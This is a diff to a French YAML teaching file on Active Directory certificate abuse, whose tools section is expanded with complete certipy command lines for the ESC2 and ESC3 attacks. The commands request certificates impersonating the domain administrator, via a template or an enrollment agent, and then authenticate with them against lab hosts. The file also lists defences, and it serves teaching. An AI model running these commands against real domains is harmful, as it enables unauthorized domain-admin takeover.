@@ -45,5 +45,6 @@ sections:
       - "**Parade** : un EKU précis par modèle, approbation obligatoire, droits resserrés."
   - titre: Outils
     points:
-      - "`certipy req -ca REDFISH-CA -template ModeleAgent` puis demande pour l'admin"
-      - "`certipy auth -pfx admin.pfx`"
+
+      - "ESC2, comme ESC1 : `certipy req -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template ModeleEsc2 -upn administrateur@domaine.lab -sid S-1-5-21-…-500`, puis `certipy auth -pfx administrateur.pfx -dc-ip 10.0.0.10`."
+      - "ESC3 : d'abord le certificat d'agent, `certipy req -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template ModeleAgent` (sans SAN) ; puis `certipy req -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template User -pfx agent.pfx -on-behalf-of 'DOMAINE\\administrateur'` — le compte est en forme `DOMAINE\\utilisateur`, pas en UPN ; enfin `certipy auth -pfx administrateur.pfx -dc-ip 10.0.0.10`."
